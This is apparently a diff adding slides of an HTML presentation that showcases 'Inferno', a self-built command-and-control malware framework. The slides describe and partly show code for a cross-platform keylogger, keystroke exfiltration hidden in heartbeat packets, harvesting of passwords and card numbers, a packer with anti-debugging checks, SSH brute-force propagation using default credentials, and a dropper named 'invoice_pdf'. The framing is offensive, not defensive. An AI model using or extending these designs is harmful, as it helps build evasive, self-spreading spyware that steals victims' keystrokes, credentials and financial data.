+<i data-lucide="utensils" class="w-8 h-8 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 3: Gluttony</h3>
+<p class="font-mono text-primary font-bold text-sm">Agent Core</p>
+<div class="progress-ring mx-auto my-2"><svg width="40" height="40"><circle class="bg" cx="20" cy="20" r="16"/><circle class="fg" cx="20" cy="20" r="16" stroke-dasharray="100.5" stroke-dashoffset="0"/></svg><span class="progress-label">100%</span></div>
+<p class="text-[#99bb9e] text-xs font-mono">~2500 LOC · Subsystems</p>
+</div>
+</div>
+</div>
+</section>
+
+<!-- ═══════════ CYCLE 4–9 SLIDE 13 ═══════════ -->
+<section data-background="#020403">
+<div class="relative z-10">
+<h2>Cycles 4–9 Overview</h2>
+<div class="grid-3">
+<div class="glass-panel text-center p-3">
+<i data-lucide="monitor" class="w-7 h-7 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 4: Avarice</h3>
+<p class="text-[#99bb9e] text-xs mb-1 font-mono">Qt6 GUI Dashboard ~3000 LOC</p>
+<div class="text-left"><ul class="text-xs"><li>7 panels, 2 dialogs</li><li>QListWidget UUID-keyed</li><li>QThread worker server</li></ul></div>
+</div>
+<div class="glass-panel text-center p-3">
+<i data-lucide="database" class="w-7 h-7 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 5: Wrath</h3>
+<p class="text-[#99bb9e] text-xs mb-1 font-mono">Database ~1500 LOC</p>
+<div class="text-left"><ul class="text-xs"><li>PostgreSQL 16 + SQLite</li><li>5 tables: agents, telemetry, loot</li><li>Hardware UUID registration</li></ul></div>
+</div>
+<div class="glass-panel text-center p-3">
+<i data-lucide="search" class="w-7 h-7 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 6: Heresy</h3>
+<p class="text-[#99bb9e] text-xs mb-1 font-mono">Analysis ~800 LOC</p>
+<div class="text-left"><ul class="text-xs"><li>Email/phone/CC/pass regex</li><li>Luhn algorithm validation</li><li>IntelAnalysisSingleton</li></ul></div>
+</div>
+</div>
+<div class="cyber-divider my-2"></div>
+<div class="grid-3">
+<div class="glass-panel text-center p-3">
+<i data-lucide="globe" class="w-7 h-7 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 7: Violence</h3>
+<p class="text-[#99bb9e] text-xs mb-1 font-mono">Cross-Platform ~2000 LOC</p>
+<div class="text-left"><ul class="text-xs"><li>Win: Winsock, WH_KBD</li><li>Mac: libproc, CGEventTap</li><li>Linux: POSIX, evdev</li></ul></div>
+</div>
+<div class="glass-panel text-center p-3">
+<i data-lucide="shield-alert" class="w-7 h-7 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 8: Deception</h3>
+<p class="text-[#99bb9e] text-xs mb-1 font-mono">Stealth ~4000 LOC</p>
+<div class="text-left"><ul class="text-xs"><li>PE packer LZ4+XOR+TLS</li><li>String obfuscation</li><li>Execution jitter 5-15s</li></ul></div>
+</div>
+<div class="glass-panel text-center p-3">
+<i data-lucide="share-2" class="w-7 h-7 text-primary mx-auto mb-1"></i>
+<h3 class="text-xs text-primary border-0">Circle 9: Treachery</h3>
+<p class="text-[#99bb9e] text-xs mb-1 font-mono">Propagation ~500 LOC</p>
+<div class="text-left"><ul class="text-xs"><li>ARP-scan → SSH brute → SCP</li><li>6 default cred pairs</li><li>Docker subnet target</li></ul></div>
+</div>
+</div>
+</div>
+</section>
+
+<!-- ═══════════ KEYLOGGER SLIDE 14 ═══════════ -->
+<section data-background="#020403">
+<div class="relative z-10">
+<h2>Keylogger Engine Architecture</h2>
+<div class="grid-2">
+<div class="glass-panel">
+<h3><i data-lucide="keyboard" class="w-4 h-4 text-primary inline mr-1"></i> OS Event Taps</h3>
+<div class="mermaid-box hover-zoom">
+<div class="mermaid">
+flowchart TB
+  subgraph mac["macOS CGEventTap"]
+    M1[CGEventTapCreate kCGSessionEventTap] --> M2[CFRunLoop thread]
+    M3[Accessibility permission]
+  end
+  subgraph win["Windows WH_KEYBOARD_LL"]
+    W1[SetWindowsHookEx] --> W2[Message loop]
+    W2 --> W3[ToUnicodeEx layout]
+  end
+  subgraph lin["Linux evdev"]
+    L1[poll /dev/input/event*] --> L2[EVIOCGBIT probe]
+    L2 --> L3[keycode→char]
+  end
+</div>
+</div>
+</div>
+<div class="glass-panel">
+<h3><i data-lucide="activity" class="w-4 h-4 text-primary inline mr-1"></i> Stealth Data Transport</h3>
+<div class="code-block hover-zoom">
+<div class="code-header"><span class="text-[#99bb9e] text-xs font-mono">client/src/Agent.cpp</span></div>
+<div class="code-body">
+<span class="kw">if</span> (opcode == <span class="tp">Opcode</span>::<span class="fn">PING</span>) {<br/>
+&nbsp;&nbsp;std::string pong_payload;<br/>
+&nbsp;&nbsp;{ std::lock_guard&lt;std::mutex&gt; lock(m_keylog_pending_mutex);<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">if</span> (!m_keylog_pending_data.<span class="fn">empty</span>())<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;pong_payload = std::<span class="fn">move</span>(m_keylog_pending_data);<br/>
+&nbsp;&nbsp;}<br/>
+&nbsp;&nbsp;m_transport.<span class="fn">sendPacket</span>(<span class="tp">Opcode</span>::<span class="fn">PONG</span>, pong_payload);<br/>
+}
+</div>
+</div>
+<ul class="mt-2"><li>Jitter: 500-3000ms random delay</li><li>MAX_BUFFER_SIZE: 1 MB ring buffer</li><li>Piggybacked via PONG packets</li></ul>
+</div>
+</div>
+</div>
+</section>
+
+<!-- ═══════════ AGENT FSM SLIDE 15 ═══════════ -->
+<section data-background="#020403">
+<div class="relative z-10">
+<h2>Agent FSM Lifecycle</h2>
+<div class="grid-2">
+<div class="glass-panel">
+<div class="mermaid-box hover-zoom">
+<div class="mermaid">
+flowchart TD
+  I[INIT] --> C[CONNECTING]
+  C -->|C2Transport success| C2[CONNECTED]
+  C -->|backoff 1s→300s ±30%| C
+  C2 -->|immediate| L[LISTENING]
+  L -->|recvRaw| D[DISPATCHING]
+  D -->|processed| L
+  L -->|connection lost| C
+  L -->|error| E[ERROR_STATE]
+  E -->|reset| I
+</div>
+</div>
+</div>
+<div class="glass-panel">
+<table>
+<tr><th>Binary</th><th>Mechanism</th></tr>
+<tr><td class="font-mono text-primary font-bold">inferno_client</td><td>Standalone daemonized</td></tr>
+<tr><td class="font-mono text-primary font-bold">inferno_agent.dylib</td><td>constructor on dlopen</td></tr>
+<tr><td class="font-mono text-primary font-bold">inferno_shim</td><td>dlopen + pause()</td></tr>
+</table>
+<div class="code-block mt-3 hover-zoom">
+<div class="code-header"><span class="text-[#99bb9e] text-xs font-mono">client/src/Agent.cpp</span></div>
+<div class="code-body">
+<span class="kw">void</span> <span class="tp">Agent</span>::<span class="fn">run</span>() {<br/>
+&nbsp;&nbsp;m_running = <span class="kw">true</span>;<br/>
+&nbsp;&nbsp;<span class="kw">while</span> (m_running) {<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">if</span> (agent::<span class="fn">isDylibShuttingDown</span>()) <span class="kw">break</span>;<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">switch</span> (m_state) {<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">case</span> INIT: <span class="fn">handleInit</span>(); <span class="kw">break</span>;<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">case</span> CONNECTING: <span class="fn">handleConnecting</span>(); <span class="kw">break</span>;<br/>
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">case</span> LISTENING: <span class="fn">handleListening</span>(); <span class="kw">break</span>;<br/>
+&nbsp;&nbsp;}}<br/>
+}
+</div>
+</div>
+</div>
+</div>
+</div>
+</section>
+
+<!-- ═══════════ PACKER SLIDE 16 ═══════════ -->
+<section data-background="#020403">
+<div class="relative z-10">
+<h2>PE Packer &amp; TLS Stub</h2>
+<div class="grid-2">
+<div class="glass-panel">
+<h3><i data-lucide="package" class="w-4 h-4 text-primary inline mr-1"></i> Packing Pipeline</h3>
+<div class="mermaid-box hover-zoom">
+<div class="mermaid">
+flowchart LR
+  PE[Linked PE] --> P[Parse sections]
+  P --> COL[Collect packable]
+  COL --> COMP[LZ4 + XOR encrypt]
+  COMP --> R[Split .reloc]
+  R --> B[Build stub]
+  B --> INJ[Inject + TLS callback]
+  INJ --> OUT[Packed PE]
+</div>
+</div>
+</div>
+<div class="glass-panel">
+<h3><i data-lucide="shield" class="w-4 h-4 text-primary inline mr-1"></i> Assembly TLS Stub</h3>
+<div class="code-block hover-zoom">
+<div class="code-header"><span class="text-[#99bb9e] text-xs font-mono">packer/stub.asm</span></div>
+<div class="code-body">
+<span class="cm">; PEB BeingDebugged check</span><br/>
+mov rax, gs:[<span class="num">0x60</span>]<br/>
+cmp byte [rax+<span class="num">2</span>], <span class="num">0</span> ; jne exit<br/><br/>
+<span class="cm">; rdtsc timing check</span><br/>
+rdtsc ; loop delay ; rdtsc<br/>
+sub eax, r12d<br/>
+cmp eax, <span class="num">50000</span> ; jg exit<br/><br/>
+<span class="cm">; rolling_xor decrypt</span><br/>
+.xor: xor byte [r14+rdi], sil<br/>
+inc edi ; cmp edi, r8d ; jb .xor
+</div>
+</div>
+<ul class="mt-2"><li>ASLR preserved</li><li>PEB Walk ROR-13 API resolving</li><li>LZ4 decompression to stack</li></ul>
+</div>
+</div>
+</div>
+</section>
+
+<!-- ═══════════ METRICS SLIDE 17 ═══════════ -->
+<section data-background="#020403">
+<div class="relative z-10">
+<h2>Overall System Metrics</h2>
+<div class="grid-3">
+<div class="stat-card"><div class="stat-value">~65</div><div class="stat-label">Source files</div></div>
+<div class="stat-card"><div class="stat-value">~15K</div><div class="stat-label">Lines of code</div></div>
+<div class="stat-card"><div class="stat-value">26</div><div class="stat-label">Test files</div></div>
+<div class="stat-card"><div class="stat-value">469</div><div class="stat-label">Git commits</div></div>
+<div class="stat-card"><div class="stat-value">24</div><div class="stat-label">Opcodes</div></div>
+<div class="stat-card"><div class="stat-value">3</div><div class="stat-label">Platforms</div></div>
+</div>
+<div class="glass-panel mt-3">
+<div class="mermaid-box hover-zoom">
+<div class="mermaid">
+pie title Code Distribution ~15K LOC
+"Wrapper Dropper" : 4000
+"Server GUI" : 3000
+"Agent Subsystems" : 2500
+"Tests" : 2000
+"Packer" : 1500
+"Common Library" : 1100
+"Other" : 900
+</div>
+</div>
+</div>
+</div>
+</section>
+
+<!-- ═══════════ CLOSING SLIDE 18 ═══════════ -->
+<section class="title-slide" data-background="#020403">
+<div class="relative z-10">
+<div class="glass-panel max-w-2xl mx-auto text-center p-8">
+<div class="flex justify-center mb-3">
+  <img src="branding_skull.png" alt="Inferno C2 Skull" class="w-16 h-16 object-contain filter drop-shadow-[0_0_15px_rgba(0,255,65,0.7)]">
+</div>
+<h1 class="text-3xl">Inferno-as-a-Service</h1>
+<p class="font-mono text-sm text-[#99bb9e] mt-2">Distributed C2 Framework</p>
+<div class="terminal max-w-md mx-auto mt-4">
+<div class="terminal-bar"><span class="terminal-dot" style="background:#ff5f56"></span><span class="terminal-dot" style="background:#ffbd2e"></span><span class="terminal-dot" style="background:#27c93f"></span><span class="text-[#55775c] text-xs ml-2 font-mono">inferno — complete</span></div>
+<div class="terminal-body text-left text-xs">
+<span class="prompt">root@inferno:~$</span> ./build/inferno_server --port 4242<br>
+<span class="output">[Server] Inferno Server listening on port 4242</span><br>
+<span class="prompt">root@inferno:~$</span> export INFERNO_TARGET_APP=DBeaver<br>
+<span class="prompt">root@inferno:~$</span> ./invoice_pdf 127.0.0.1 4242<br>
+<span class="output">[MainWindow] Agent connected from 127.0.0.1</span><br>
+<span class="prompt">root@inferno:~$</span> <span class="output">_</span><span class="terminal-cursor"></span>
+</div>
+</div>
+<div class="flex flex-wrap justify-center gap-3 mt-4">
+<span class="badge badge-complete">9/9 Circles Complete</span>
+<span class="badge badge-complete">C++17</span>
+<span class="badge badge-complete">Qt6</span>
+<span class="badge badge-complete">OpenSSL 3</span>
+</div>
+</div>
+</div>
+</section>
+
+</div></div>
+<script src="https://cdn.jsdelivr.net/npm/reveal.js@4.3.1/dist/reveal.js"></script>
+<script type="module" src="presentation.js"></script>
+</body>
+</html>
